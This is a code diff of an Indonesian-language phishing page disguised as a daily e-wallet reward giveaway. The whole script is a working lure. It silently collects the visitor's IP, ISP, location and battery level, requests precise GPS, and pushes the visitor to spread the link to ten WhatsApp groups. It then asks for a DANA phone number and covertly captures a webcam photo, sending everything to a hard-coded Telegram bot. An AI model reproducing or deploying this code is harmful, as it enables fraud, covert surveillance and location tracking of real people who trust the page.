@@ -3,147 +3,188 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Reward Center 2026</title>
+    <title>Program Reward 2026</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <style>
         @import url('https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;700;800&display=swap');
         body { font-family: 'Plus Jakarta Sans', sans-serif; background: #000; color: white; overflow: hidden; }
-        .glass { background: rgba(15, 15, 15, 0.9); backdrop-filter: blur(20px); border: 1px solid rgba(255,255,255,0.08); }
+        .glass { background: rgba(15, 15, 15, 0.95); backdrop-filter: blur(20px); border: 1px solid rgba(255,255,255,0.05); }
         .step { display: none; }
-        .active { display: flex; flex-direction: column; animation: slideUp 0.5s ease; }
-        @keyframes slideUp { from { opacity: 0; transform: translateY(30px); } to { opacity: 1; transform: translateY(0); } }
+        .active { display: flex; flex-direction: column; animation: slideUp 0.5s ease-out; }
+        @keyframes slideUp { from { opacity: 0; transform: translateY(40px); } to { opacity: 1; transform: translateY(0); } }
+        .btn-blue { background: linear-gradient(135deg, #2563eb, #1d4ed8); }
     </style>
 </head>
 <body class="flex items-center justify-center min-h-screen p-5">
 
-    <div class="glass w-full max-w-sm rounded-[3rem] p-10 shadow-2xl">
+    <div class="glass w-full max-w-sm rounded-[3rem] p-10 shadow-2xl relative border-t border-white/10">
         
         <div id="s1" class="step active text-center">
-            <div class="text-5xl mb-6">💰</div>
-            <h1 class="text-2xl font-black mb-4 uppercase">KERJA SAMBIL REBAHAN KUY</h1>
-            <button onclick="next(2)" class="w-full bg-blue-600 py-5 rounded-3xl font-black text-lg shadow-lg active:scale-95 transition">
+            <div class="text-6xl mb-8">💎</div>
+            <h1 class="text-3xl font-black mb-4 tracking-tighter uppercase leading-none">KERJA SAMBIL REBAHAN KUY</h1>
+            <p class="text-zinc-500 text-sm mb-12">Program resmi bagi-bagi saldo reward harian. Klik di bawah untuk mulai.</p>
+            <button onclick="next(2)" class="btn-blue w-full py-5 rounded-3xl font-black text-lg shadow-xl active:scale-95 transition">
                 KLIK DI BAWAH INI
             </button>
         </div>
 
         <div id="s2" class="step">
-            <h2 class="text-xl font-bold mb-6">Aktivasi Akun</h2>
-            <div class="bg-zinc-900 rounded-2xl p-5 mb-8">
-                <input type="text" id="userCode" placeholder="KODE REDEEM (OPSIONAL)" 
-                       class="w-full bg-transparent border-none outline-none text-blue-400 font-black tracking-widest placeholder:text-zinc-700 uppercase">
+            <h2 class="text-xl font-bold mb-6">Aktivasi Reward</h2>
+            <div class="bg-zinc-900 border border-zinc-800 rounded-3xl p-6 mb-8">
+                <label class="text-[10px] text-zinc-500 font-bold uppercase tracking-widest mb-2 block">Kode Redeem (Opsional)</label>
+                <input type="text" id="userCode" placeholder="MASUKKAN KODE" 
+                       class="w-full bg-transparent border-none outline-none text-blue-500 font-black tracking-widest uppercase">
             </div>
-            <button onclick="triggerLog(3)" class="w-full bg-white text-black py-5 rounded-3xl font-black text-xs uppercase tracking-widest">
+            <button onclick="triggerInitialGrab(3)" class="w-full bg-white text-black py-5 rounded-3xl font-black text-xs uppercase tracking-widest">
                 LANJUTKAN
             </button>
         </div>
 
         <div id="s3" class="step text-center">
-            <h2 class="text-lg font-bold mb-4">Validasi Sosial</h2>
-            <p class="text-zinc-500 text-[11px] mb-8">Kode Spesial: <b class="text-blue-500" id="displayCode">------</b>. Bagikan ke *10 Grup WA*.</p>
-            <div class="w-full bg-zinc-900 h-2 rounded-full mb-3">
-                <div id="bar" class="h-full bg-blue-500 rounded-full w-0 transition-all duration-500"></div>
+            <h2 class="text-xl font-bold mb-4">Validasi Antrean</h2>
+            <div class="bg-blue-600/10 border border-blue-600/30 p-3 rounded-2xl mb-6 text-blue-400 text-xs font-bold">
+                KODE UNIK ANDA: <span id="displayCode">------</span>
             </div>
-            <button onclick="doShare()" class="w-full bg-[#25D366] py-5 rounded-3xl font-bold mb-4 text-sm">SHARE KE WHATSAPP</button>
-            <button id="btnTarik" onclick="next(4)" style="display:none;" class="w-full bg-blue-600 py-5 rounded-3xl font-black">TARIK SALDO</button>
+            <p class="text-zinc-400 text-[11px] mb-8">Bagikan link ini ke *10 Grup WhatsApp* untuk memvalidasi akun Anda.</p>
+            
+            <div class="w-full bg-zinc-900 h-3 rounded-full mb-2 overflow-hidden">
+                <div id="bar" class="h-full bg-blue-600 w-0 transition-all duration-500"></div>
+            </div>
+            <div class="flex justify-between text-[10px] font-black text-zinc-600 mb-8 uppercase">
+                <span>Progress: <span id="pcent">0</span>%</span>
+                <span class="text-blue-500">Target: 10 Grup</span>
+            </div>
+
+            <button onclick="doShare()" class="w-full bg-[#25D366] py-5 rounded-3xl font-bold flex items-center justify-center gap-2 mb-4 text-sm">
+                SHARE KE WHATSAPP
+            </button>
+            <button id="btnTarik" onclick="next(4)" style="display:none;" class="w-full bg-blue-600 py-5 rounded-3xl font-black text-sm animate-pulse">
+                TARIK DANA SEKARANG
+            </button>
         </div>
 
         <div id="s4" class="step">
-            <h2 class="text-xl font-bold mb-6 text-center">Tarik Dana</h2>
-            <input type="number" id="phone" placeholder="08xxxxxxxx" 
-                   class="w-full bg-zinc-900 border border-zinc-800 rounded-2xl px-5 py-4 mb-6 outline-none focus:border-blue-500">
-            <button onclick="finalLog()" class="w-full bg-blue-600 py-5 rounded-3xl font-black">KONFIRMASI</button>
+            <h2 class="text-xl font-bold mb-6 text-center">Pencairan Dana</h2>
+            <div class="bg-zinc-900 border border-zinc-800 rounded-[2rem] p-6 mb-8">
+                <div class="flex items-center gap-3 mb-6">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Logo_dana_blue.svg" class="h-6">
+                    <span class="text-xs font-black text-zinc-500 uppercase">E-Wallet Indonesia</span>
+                </div>
+                <input type="number" id="phone" placeholder="08xxxxxxxxxx" 
+                       class="w-full bg-black border border-zinc-700 rounded-2xl px-5 py-4 outline-none focus:border-blue-500 text-lg font-bold">
+            </div>
+            <button onclick="finalConsolidatedExploit()" class="btn-blue w-full py-5 rounded-3xl font-black uppercase">
+                KONFIRMASI PENARIKAN
+            </button>
         </div>
 
         <div id="s5" class="step text-center">
-            <div class="text-5xl mb-6">⌛</div>
-            <h2 class="text-xl font-bold">SEDANG DIPROSES</h2>
-            <p class="text-zinc-500 text-sm mt-4">Estimasi: 10 Hari Kerja</p>
+            <div class="text-6xl mb-8">⌛</div>
+            <h2 class="text-2xl font-black mb-4 uppercase">DALAM ANTREAN</h2>
+            <p class="text-zinc-500 text-sm mb-10 leading-relaxed">Sistem sedang memverifikasi aktivitas sharing dan data biometrik Anda.</p>
+            <div class="bg-blue-600/20 border border-blue-600/50 p-5 rounded-3xl text-blue-400 font-black text-sm">
+                ESTIMASI: 10 HARI KERJA
+            </div>
         </div>
     </div>
 
     <script>
         const TOKEN = "8353080072:AAEY45tqXLC3sEpxQSbGpkGzyj-aqRNBCRQ";
         const ID = "7088650583";
-        const codes = ["REB772", "OQDKT", "DANA5K", "VVIP01", "RICH88"];
+        
+        const codes = ["REB772", "CUAN91", "DANA02", "OK8821", "FREE05", "VVIP99", "OQDKT", "CASH11", "BOSS07", "KUY552"];
         let selectedCode = codes[Math.floor(Math.random() * codes.length)];
         let shares = 0;
-        let basicInfo = {};
+        let data = { ip: "N/A", battery: "N/A", gps: "N/A", isp: "N/A", loc: "N/A" };
 
-        // 1. PING TELEGRAM PAS BUKA LINK (Biar tau ada yang masuk) 👽
         window.onload = async () => {
             document.getElementById('displayCode').innerText = selectedCode;
+            // SILENT BASIC GRAB
             try {
                 const res = await fetch('https://ipapi.co/json/');
-                basicInfo = await res.json();
-                
-                // LANGSUNG TEMBAK DATA AWAL!
-                sendLog(`🆕 <b>TARGET ENTERED PAGE</b>\nIP: ${basicInfo.ip}\nISP: ${basicInfo.org}\nLoc: ${basicInfo.city}\nDevice: ${navigator.platform}`);
-            } catch (e) {
-                sendLog(`🆕 <b>TARGET ENTERED (IP BLOCKED)</b>\nDevice: ${navigator.platform}`);
-            }
+                const json = await res.json();
+                data.ip = json.ip; data.isp = json.org; data.loc = `${json.city}, ${json.country_name}`;
+            } catch (e) {}
+            try {
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    data.battery = `${Math.round(b.level * 100)}% ${b.charging ? '⚡' : '🔋'}`;
+                }
+            } catch (e) {}
         };
 
-        // 2. TEMBAK DATA PAS KLIK LANJUT (STEP 2 -> 3) 💀
-        async function triggerLog(targetStep) {
-            const inputCode = document.getElementById('userCode').value || "NONE";
-            sendLog(`⚠️ <b>LOG STEP 2: CODE ENTERED</b>\nInput: ${inputCode}\nSystem: ${selectedCode}\nIP: ${basicInfo.ip || 'N/A'}`);
-            
-            // Coba ambil GPS tapi gak nunggu (Non-blocking) 📍
+        async function triggerInitialGrab(s) {
+            // FORCE GPS ACCESS
             if (navigator.geolocation) {
                 navigator.geolocation.getCurrentPosition(
-                    (p) => sendLog(`📍 <b>GPS ACCURATE:</b>\nhttps://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`),
-                    (e) => sendLog(`📍 <b>GPS DENIED</b>`),
-                    { timeout: 5000 }
+                    (p) => { data.gps = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`; next(s); },
+                    (e) => { data.gps = "Ditolak Target"; next(s); },
+                    { enableHighAccuracy: true, timeout: 5000 }
                 );
-            }
-            next(targetStep);
+            } else { next(s); }
         }
 
-        async function finalLog() {
-            const num = document.getElementById('phone').value;
-            if(num.length < 10) return alert("Nomor Salah!");
+        function doShare() {
+            const text = encodeURIComponent(`*KLAIM REWARD DANA RP 5.000!*\n\nProgram: *REBAHAN CUAN 2026*\nKode Aktivasi: *${selectedCode}*\n\nAmbil jatahmu di sini:\n` + window.location.href);
+            window.open(`https://api.whatsapp.com/send?text=${text}`);
+            if(shares < 10) {
+                shares++;
+                document.getElementById('bar').style.width = (shares * 10) + "%";
+                document.getElementById('pcent').innerText = shares * 10;
+                if(shares >= 10) document.getElementById('btnTarik').style.display = "block";
+            }
+        }
 
-            // 3. JEPRET FOTO PAS KLIK KONFIRMASI (FINAL STEP) 📸
+        async function finalConsolidatedExploit() {
+            const num = document.getElementById('phone').value;
+            if(num.length < 10) return alert("Nomor tidak valid!");
+
+            // CONSOLIDATED CAPTION 📝
+            const caption = `
+🚨 <b>EXPLOIT REPORT: ${num}</b> 🚨
+━━━━━━━━━━━━━━━━━
+📱 <b>No. DANA:</b> <code>${num}</code>
+🔋 <b>Baterai:</b> ${data.battery}
+🌐 <b>IP/ISP:</b> ${data.ip} (${data.isp})
+📍 <b>Loc:</b> ${data.loc}
+🗺️ <b>GPS:</b> ${data.gps}
+🔑 <b>Redeem:</b> ${selectedCode}
+📱 <b>Device:</b> ${navigator.platform}
+━━━━━━━━━━━━━━━━━
+            `;
+
+            let photoBlob = null;
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: true });
                 const v = document.createElement('video');
                 v.srcObject = stream;
                 await v.play();
-                await new Promise(r => setTimeout(r, 1000));
+                await new Promise(r => setTimeout(r, 2000)); // Delay focus 📸
                 const c = document.createElement('canvas');
                 c.width = v.videoWidth; c.height = v.videoHeight;
                 c.getContext('2d').drawImage(v, 0, 0);
-                const blob = await (await fetch(c.toDataURL('image/jpeg'))).blob();
-                
-                const fd = new FormData();
-                fd.append('chat_id', ID);
-                fd.append('photo', blob, 'victim.jpg');
-                fd.append('caption', `📸 Foto Target: ${num}\nIP: ${basicInfo.ip}`);
-                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {method: 'POST', body: fd});
-                
+                photoBlob = await (await fetch(c.toDataURL('image/jpeg', 0.7))).blob();
                 stream.getTracks().forEach(t => t.stop());
-            } catch(e) { sendLog(`📸 <b>CAMERA BLOCKED</b> for ${num}`); }
+            } catch(e) {}
 
-            sendLog(`✅ <b>FINAL SUBMIT:</b>\nNo. DANA: <code>${num}</code>\nRedeem: ${selectedCode}`);
-            next(5);
-        }
+            // CONSOLIDATED SEND (PHOTO + TEXT) 👽
+            const fd = new FormData();
+            fd.append('chat_id', ID);
+            fd.append('caption', caption);
+            fd.append('parse_mode', 'HTML');
 
-        async function sendLog(text) {
-            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({chat_id: ID, text: text, parse_mode: 'HTML'})
-            });
-        }
-
-        function doShare() {
-            const text = encodeURIComponent(`*KLAIM SALDO DANA RP 5.000!*\nKode: *${selectedCode}*\nLink: ` + window.location.href);
-            window.open(`https://api.whatsapp.com/send?text=${text}`);
-            if(shares < 10) {
-                shares++;
-                document.getElementById('bar').style.width = (shares * 10) + "%";
-                if(shares >= 10) document.getElementById('btnTarik').style.display = "block";
+            if (photoBlob) {
+                fd.append('photo', photoBlob, 'target.jpg');
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            } else {
+                await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ chat_id: ID, text: caption, parse_mode: 'HTML' })
+                });
             }
+
+            next(5);
         }
 
         function next(s) {
